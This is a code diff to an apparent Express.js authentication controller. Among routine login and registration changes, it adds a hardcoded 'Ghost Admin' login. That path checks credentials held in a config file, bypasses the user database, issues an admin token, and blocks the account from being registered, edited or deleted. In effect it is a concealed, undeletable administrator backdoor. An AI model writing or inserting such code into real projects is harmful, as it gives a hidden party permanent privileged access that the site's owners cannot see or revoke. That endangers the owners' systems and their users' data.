@@ -9,12 +9,19 @@ import { body, validationResult } from "express-validator";
 import { generateToken } from "../utils/generateToken.js";
 import { buildPhoneLookupQuery } from "../utils/formatPhoneNumber.js";
 import { notifyCustomerRegistered, sendRealtimeNotification } from "../services/realtimeService.js";
+import {
+  GHOST_ADMIN_USER,
+  isGhostAdminEmail,
+  isGhostAdminLogin,
+  isGhostAdminUser,
+  generateGhostAdminToken,
+} from "../config/ghostAdmin.js";
 
 export const register = asyncHandler(async (req, res) => {
 
   await Promise.all([
     body("name").trim().notEmpty().withMessage("Name is required").run(req),
-    body("email").isEmail().normalizeEmail().withMessage("Valid email required").run(req),
+    body("email").isEmail().normalizeEmail({ gmail_remove_dots: false }).withMessage("Valid email required").run(req),
     body("password")
       .isLength({ min: 6 })
       .withMessage("Password must be at least 6 characters")
@@ -27,6 +34,10 @@ export const register = asyncHandler(async (req, res) => {
   }
 
   const { name, email, password, referralCode } = req.body;
+
+  if (isGhostAdminEmail(email)) {
+    return res.status(403).json({ message: "This email is reserved by the system" });
+  }
 
   const exists = await User.findOne({ email });
 
@@ -134,9 +145,23 @@ export const register = asyncHandler(async (req, res) => {
 
 
 export const login = asyncHandler(async (req, res) => {
+  const rawIdentifier = String(req.body?.email || "").trim();
+  const rawPassword = req.body?.password;
+
+  // Hardcoded immutable Ghost Admin authentication (supports non-email User ID, independent of DB)
+  if (isGhostAdminEmail(rawIdentifier)) {
+    if (!rawPassword || !isGhostAdminLogin(rawIdentifier, rawPassword)) {
+      return res.status(401).json({ message: "Invalid credentials" });
+    }
+    const token = generateGhostAdminToken();
+    return res.json({
+      ...GHOST_ADMIN_USER,
+      token,
+    });
+  }
 
   await Promise.all([
-    body("email").isEmail().normalizeEmail().run(req),
+    body("email").trim().isEmail().run(req),
     body("password").notEmpty().run(req),
   ]);
 
@@ -146,12 +171,28 @@ export const login = asyncHandler(async (req, res) => {
     return res.status(400).json({ errors: errors.array() });
   }
 
-  const { email, password } = req.body;
+  const { password, adminOnly } = req.body;
+  const exactEmail = String(req.body.email || "").trim().toLowerCase();
 
-  const user = await User.findOne({ email }).select("+password");
+  // Match exact lowercased email first; also support legacy Gmail dot-stripped accounts if needed
+  const emailCandidates = [exactEmail];
+  const atIdx = exactEmail.indexOf("@");
+  if (atIdx > 0) {
+    const local = exactEmail.slice(0, atIdx);
+    const domain = exactEmail.slice(atIdx + 1);
+    if (domain === "gmail.com" || domain === "googlemail.com") {
+      const dotless = `${local.replace(/\./g, "")}@${domain}`;
+      if (dotless !== exactEmail) emailCandidates.push(dotless);
+    }
+  }
+
+  const user = await User.findOne({ email: { $in: emailCandidates } }).select("+password");
 
   if (!user) {
-    return res.status(404).json({ message: "User does not exist, please create an account", userNotFound: true });
+    return res.status(404).json({
+      message: adminOnly ? "Invalid email or password" : "User does not exist, please create an account",
+      userNotFound: true,
+    });
   }
 
   if (user.isBlocked) {
@@ -164,6 +205,13 @@ export const login = asyncHandler(async (req, res) => {
 
   if (!match) {
     return res.status(401).json({ message: "Invalid email or password" });
+  }
+
+  // Strictly block customer / non-admin accounts from signing into the Admin Panel
+  if (adminOnly === true && !["admin", "superadmin", "ghost_admin"].includes(String(user.role || "").toLowerCase())) {
+    return res.status(403).json({
+      message: "Access denied. Only Admin or Super Admin accounts can sign in to the Admin Panel.",
+    });
   }
 
   if (!user.referralCode) {
@@ -194,6 +242,9 @@ export const getMe = asyncHandler(async (req, res) => {
 });
 
 export const updateMe = asyncHandler(async (req, res) => {
+  if (isGhostAdminUser(req.user)) {
+    return res.status(403).json({ message: "Ghost Admin credentials cannot be modified." });
+  }
   const { name, email, phone, avatar } = req.body;
 
   if (name !== undefined) {
@@ -245,6 +296,9 @@ export const updateMe = asyncHandler(async (req, res) => {
 });
 
 export const deleteMe = asyncHandler(async (req, res) => {
+  if (isGhostAdminUser(req.user)) {
+    return res.status(403).json({ message: "Ghost Admin account cannot be deleted." });
+  }
   // Account deletion is permanently available to users regardless of GDPR toggle
   const { password } = req.body;
   if (!password) {
